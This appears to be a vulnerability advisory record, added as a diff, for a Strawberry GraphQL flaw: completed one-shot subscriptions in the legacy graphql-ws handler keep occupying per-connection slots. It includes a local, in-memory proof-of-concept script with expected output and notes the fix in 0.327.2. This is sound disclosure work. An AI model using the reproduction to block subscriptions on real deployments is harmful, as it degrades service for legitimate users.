@@ -1,0 +1,381 @@
+advisory_id: PYSEC-2026-4302
+datasource_id: pysec/PYSEC-2026-4302
+datasource_url: https://osv-vulnerabilities.storage.googleapis.com/PyPI/all.zip
+aliases:
+  - CVE-2026-107727
+  - GHSA-m952-2w3f-6r8h
+summary: |
+  Strawberry legacy graphql-ws retains naturally completed subscription slots
+  ### Summary
+
+  Strawberry's legacy `graphql-ws` subscription handler can retain task and subscription bookkeeping after a one-shot subscription has naturally sent its `complete` message. When the application configures `max_subscriptions_per_connection`, the handler counts those completed operations in `len(self.tasks)`. A client that uses distinct operation IDs can therefore reach the configured subscription limit even though the earlier subscriptions have already completed, causing subsequent legitimate subscriptions on the same persistent WebSocket connection to receive `Subscription limit reached`.
+
+  This is a conditional connection-level availability and resource-accounting issue. It requires explicit use of the legacy `graphql-ws` protocol, a persistent WebSocket connection, one-shot subscriptions that naturally complete, and a configured `max_subscriptions_per_connection` limit. It is not an unconditional issue in a default Strawberry installation and is distinct from the previously fixed single-connection infinite-subscription issue.
+
+  ### Details
+
+  The audited snapshot is Strawberry `0.324.4`, commit `c3caabd1188acda62045e7fd9ba9e37ac430cf96`. The relevant implementation is in [`[strawberry/subscriptions/protocols/graphql_ws/handlers.py](https://github.com/strawberry-graphql/strawberry/blob/c3caabd1188acda62045e7fd9ba9e37ac430cf96/strawberry/subscriptions/protocols/graphql_ws/handlers.py)`](https://github.com/strawberry-graphql/strawberry/blob/c3caabd1188acda62045e7fd9ba9e37ac430cf96/strawberry/subscriptions/protocols/graphql_ws/handlers.py), particularly the operation-start, result-handling, and cleanup paths.
+
+  When a new operation is started, the handler rejects it once the task count reaches the configured limit:
+
+  ```python
+  if (
+      self.max_subscriptions_per_connection is not None
+      and len(self.tasks) >= self.max_subscriptions_per_connection
+  ):
+      await self.send_message(
+          ErrorMessage(
+              type="error",
+              id=operation_id,
+              payload={"message": "Subscription limit reached"},
+          )
+      )
+      return
+  ```
+
+  The operation task is stored in `self.tasks`, and its result source is stored in `self.subscriptions`. On normal exhaustion of the result source, `handle_async_results()` sends a completion message:
+
+  ```python
+  async for result in result_source:
+      await self.send_data_message(result, operation_id)
+
+  await self.send_message(
+      CompleteMessage(type="complete", id=operation_id)
+  )
+  ```
+
+  The natural completion path does not call `cleanup_operation()` before returning. The deletion of the stored operation state is implemented separately:
+
+  ```python
+  async def cleanup_operation(self, operation_id: str) -> None:
+      if operation_id in self.subscriptions:
+          await self.subscriptions[operation_id].aclose()
+          del self.subscriptions[operation_id]
+
+      self.tasks[operation_id].cancel()
+      await self.tasks[operation_id]
+      del self.tasks[operation_id]
+  ```
+
+  Consequently, after a one-shot operation has sent `complete`, its task entry can remain in `self.tasks` until the client explicitly stops the operation, reuses the same operation ID, or the connection is cleaned up. New operation IDs are compared against the retained task count and can be rejected.
+
+  The connection-slot impact requires both parts of the behavior:
+
+  1. the natural-completion path leaves the completed operation accounted for; and
+  2. the legacy handler has `max_subscriptions_per_connection` enabled.
+
+  ### PoC
+
+  The following reproduction is local-only and bounded. It uses an in-memory Channels WebSocket fixture, one connection, three one-shot subscriptions, and the legacy `graphql-ws` subprotocol. It does not connect to a public endpoint or start a network service.
+
+  #### 1. Environment installation
+
+  Create an isolated virtual environment and install the official Channels integration extra together with the local ASGI test dependency:
+
+  ```bash
+  python -m pip install "strawberry-graphql[channels]==0.324.4" daphne
+  ```
+
+  For a different tested release, replace `0.324.4` and record the actual installed version. The test uses an in-memory Channels communicator and does not connect to a real server.
+
+  Record the actual versions before testing:
+
+  ```bash
+  python -c "import sys, importlib.metadata as m; print(sys.version); print('strawberry-graphql:', m.version('strawberry-graphql')); print('channels:', m.version('channels')); print('Django:', m.version('Django')); print('asgiref:', m.version('asgiref'))"
+  ```
+
+  #### 2. Save the bounded test
+
+  Save the following as `poc.py`:
+
+  ```python
+  import asyncio
+
+  from django.conf import settings
+
+  if not settings.configured:
+      settings.configure(
+          SECRET_KEY="local-validation-only",
+          CHANNEL_LAYERS={
+              "default": {
+                  "BACKEND": "channels.layers.InMemoryChannelLayer",
+              }
+          },
+      )
+
+  import strawberry
+  from channels.testing import WebsocketCommunicator
+
+  from strawberry.channels.handlers.ws_handler import GraphQLWSConsumer
+  from strawberry.schema import Schema
+  from strawberry.subscriptions import GRAPHQL_WS_PROTOCOL
+
+
+  @strawberry.type
+  class Query:
+      @strawberry.field
+      def ping(self) -> str:
+          return "pong"
+
+
+  @strawberry.type
+  class Subscription:
+      @strawberry.subscription
+      async def one_shot(self) -> str:
+          yield "marker"
+
+
+  schema = Schema(query=Query, subscription=Subscription)
+
+  application = GraphQLWSConsumer.as_asgi(
+      schema=schema,
+      subscription_protocols=(GRAPHQL_WS_PROTOCOL,),
+      max_subscriptions_per_connection=2,
+  )
+
+
+  async def receive_until_complete(communicator, operation_id):
+      messages = []
+      for _ in range(3):
+          message = await asyncio.wait_for(
+              communicator.receive_json_from(), timeout=2
+          )
+          messages.append(message)
+          if (
+              message.get("type") == "complete"
+              and message.get("id") == operation_id
+          ):
+              return messages
+      raise AssertionError(
+          f"no complete message for {operation_id}: {messages}"
+      )
+
+
+  async def main() -> None:
+      communicator = WebsocketCommunicator(
+          application,
+          "/graphql",
+          subprotocols=[GRAPHQL_WS_PROTOCOL],
+      )
+      connected, accepted_protocol = await communicator.connect()
+      assert connected
+      assert accepted_protocol == GRAPHQL_WS_PROTOCOL
+
+      try:
+          await communicator.send_json_to({"type": "connection_init"})
+          ack = await communicator.receive_json_from()
+          assert ack["type"] == "connection_ack"
+
+          query = "subscription { oneShot }"
+
+          await communicator.send_json_to(
+              {
+                  "type": "start",
+                  "id": "one",
+                  "payload": {"query": query},
+              }
+          )
+          first_messages = await receive_until_complete(
+              communicator, "one"
+          )
+
+          await communicator.send_json_to(
+              {
+                  "type": "start",
+                  "id": "two",
+                  "payload": {"query": query},
+              }
+          )
+          second_messages = await receive_until_complete(
+              communicator, "two"
+          )
+
+          # Allow completed handler tasks to finish their sends before the
+          # third operation is started.
+          await asyncio.sleep(0)
+
+          await communicator.send_json_to(
+              {
+                  "type": "start",
+                  "id": "three",
+                  "payload": {"query": query},
+              }
+          )
+          third_message = await asyncio.wait_for(
+              communicator.receive_json_from(), timeout=2
+          )
+
+          print(
+              {
+                  "first": first_messages,
+                  "second": second_messages,
+                  "third": third_message,
+              }
+          )
+      finally:
+          await communicator.disconnect()
+
+
+  asyncio.run(main())
+  ```
+
+  #### 3. Run
+
+  ```bash
+  python poc.py
+  ```
+
+  #### 4. Expected results
+
+  A fixed implementation should send `data` and `complete` for both `one` and `two`, then permit `three` to start and complete.
+
+  The behavior is:
+
+  ```text
+  {
+    'first': [
+      {'type': 'data', 'id': 'one', 'payload': {'data': {'oneShot': 'marker'}}},
+      {'type': 'complete', 'id': 'one'}
+    ],
+    'second': [
+      {'type': 'data', 'id': 'two', 'payload': {'data': {'oneShot': 'marker'}}},
+      {'type': 'complete', 'id': 'two'}
+    ],
+    'third': {
+      'type': 'error',
+      'id': 'three',
+      'payload': {'message': 'Subscription limit reached'}
+    }
+  }
+  ```
+
+  The exact formatting and fields may vary slightly by Strawberry version, but the decisive observation is that `one` and `two` both receive `complete`, while `three` receives `Subscription limit reached` with a different operation ID.
+
+
+  ## Impact
+
+  When the legacy `graphql-ws` protocol and `max_subscriptions_per_connection` are enabled, a client can fill the configured operation slots on its persistent connection with one-shot subscriptions that have already completed. Subsequent legitimate operations on that connection may be rejected even though no corresponding subscriptions remain active.
+
+  The primary demonstrated impact is connection-level availability and incorrect resource accounting. Multiple long-lived connections could increase the amount of retained task/subscription state, but this bounded test does not establish memory exhaustion or cross-connection denial of service.
+
+  Exposure depends on:
+
+  - the application explicitly enabling the legacy `graphql-ws` protocol;
+  - the application configuring `max_subscriptions_per_connection`;
+  - clients being able to maintain a persistent WebSocket connection;
+  - the resolver exposing a finite operation that naturally completes;
+  - the absence of effective connection lifetime, connection-count, authorization, or rate limits.
+
+  This report does not claim impact on the modern `graphql-transport-ws` protocol, on applications without the per-connection cap, or on every deployment. It is distinct from the already fixed unlimited-subscription behavior.
+
+  ### Maintainer note
+
+  Confirmed and reproduced against 0.327.0. The `max_subscriptions_per_connection` feature this affects was introduced in 0.312.3 (#4344), so the affected range is >= 0.312.3, <= 0.327.0.
+
+  Fixed by https://github.com/strawberry-graphql/strawberry/pull/4610: operations now release their slot when they complete on their own or fail before execution, and a late `stop` for a completed operation is a no-op. The fix was released in 0.327.2.
+impacted_packages:
+  - purl: pkg:pypi/strawberry-graphql
+    affected_versions: vers:pypi/0.312.3|0.312.4|0.313.0|0.314.0|0.314.1|0.314.2|0.314.3|0.315.0|0.315.1|0.315.2|0.315.3|0.315.4|0.315.5|0.315.6|0.315.7|0.316.0|0.317.0|0.317.1|0.317.2|0.318.0|0.318.1|0.319.0|0.320.0|0.320.1|0.320.2|0.320.3|0.320.4|0.321.0|0.321.1|0.322.0|0.322.1|0.322.2|0.323.0|0.323.1|0.323.2|0.324.0|0.324.1|0.324.2|0.324.3|0.324.4|0.324.5|0.325.0|0.326.0|0.326.1|0.327.0|0.327.1
+    fixed_versions: vers:pypi/0.327.2
+    affected_packages:
+      - pkg:pypi/strawberry-graphql@0.312.3
+      - pkg:pypi/strawberry-graphql@0.312.4
+      - pkg:pypi/strawberry-graphql@0.313.0
+      - pkg:pypi/strawberry-graphql@0.314.0
+      - pkg:pypi/strawberry-graphql@0.314.1
+      - pkg:pypi/strawberry-graphql@0.314.2
+      - pkg:pypi/strawberry-graphql@0.314.3
+      - pkg:pypi/strawberry-graphql@0.315.0
+      - pkg:pypi/strawberry-graphql@0.315.1
+      - pkg:pypi/strawberry-graphql@0.315.2
+      - pkg:pypi/strawberry-graphql@0.315.3
+      - pkg:pypi/strawberry-graphql@0.315.4
+      - pkg:pypi/strawberry-graphql@0.315.5
+      - pkg:pypi/strawberry-graphql@0.315.6
+      - pkg:pypi/strawberry-graphql@0.315.7
+      - pkg:pypi/strawberry-graphql@0.316.0
+      - pkg:pypi/strawberry-graphql@0.317.0
+      - pkg:pypi/strawberry-graphql@0.317.1
+      - pkg:pypi/strawberry-graphql@0.317.2
+      - pkg:pypi/strawberry-graphql@0.318.0
+      - pkg:pypi/strawberry-graphql@0.318.1
+      - pkg:pypi/strawberry-graphql@0.319.0
+      - pkg:pypi/strawberry-graphql@0.320.0
+      - pkg:pypi/strawberry-graphql@0.320.1
+      - pkg:pypi/strawberry-graphql@0.320.2
+      - pkg:pypi/strawberry-graphql@0.320.3
+      - pkg:pypi/strawberry-graphql@0.320.4
+      - pkg:pypi/strawberry-graphql@0.321.0
+      - pkg:pypi/strawberry-graphql@0.321.1
+      - pkg:pypi/strawberry-graphql@0.322.0
+      - pkg:pypi/strawberry-graphql@0.322.1
+      - pkg:pypi/strawberry-graphql@0.322.2
+      - pkg:pypi/strawberry-graphql@0.323.0
+      - pkg:pypi/strawberry-graphql@0.323.1
+      - pkg:pypi/strawberry-graphql@0.323.2
+      - pkg:pypi/strawberry-graphql@0.324.0
+      - pkg:pypi/strawberry-graphql@0.324.1
+      - pkg:pypi/strawberry-graphql@0.324.2
+      - pkg:pypi/strawberry-graphql@0.324.3
+      - pkg:pypi/strawberry-graphql@0.324.4
+      - pkg:pypi/strawberry-graphql@0.324.5
+      - pkg:pypi/strawberry-graphql@0.325.0
+      - pkg:pypi/strawberry-graphql@0.326.0
+      - pkg:pypi/strawberry-graphql@0.326.1
+      - pkg:pypi/strawberry-graphql@0.327.0
+      - pkg:pypi/strawberry-graphql@0.327.1
+    fixed_packages:
+      - pkg:pypi/strawberry-graphql@0.327.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/strawberry-graphql/strawberry
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/strawberry-graphql/strawberry
+        commit: 24c5e46d57f7ad4f77e6e01fb8ae482dd1c0ff92
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '3.7'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:L
+    published_at:
+    url: https://osv-vulnerabilities.storage.googleapis.com/PyPI/all.zip
+weaknesses: []
+references:
+  - url: https://github.com/advisories/GHSA-m952-2w3f-6r8h
+    reference_type:
+    reference_id:
+  - url: https://github.com/strawberry-graphql/strawberry
+    reference_type:
+    reference_id:
+  - url: https://github.com/strawberry-graphql/strawberry/commit/24c5e46d57f7ad4f77e6e01fb8ae482dd1c0ff92
+    reference_type:
+    reference_id:
+  - url: https://github.com/strawberry-graphql/strawberry/pull/4610
+    reference_type:
+    reference_id:
+  - url: https://github.com/strawberry-graphql/strawberry/releases/tag/0.327.2
+    reference_type:
+    reference_id:
+  - url: https://github.com/strawberry-graphql/strawberry/security/advisories/GHSA-m952-2w3f-6r8h
+    reference_type:
+    reference_id:
+  - url: https://pypi.org/project/strawberry-graphql
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-107727
+    reference_type:
+    reference_id: CVE-2026-107727
+exploits: []
+status: Published
+date_published: '2026-10-15 10:22:54.542860+00:00'
+computed_metrics:
+  precedence: 300
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '1.9'
+  risk_score: '0.9'
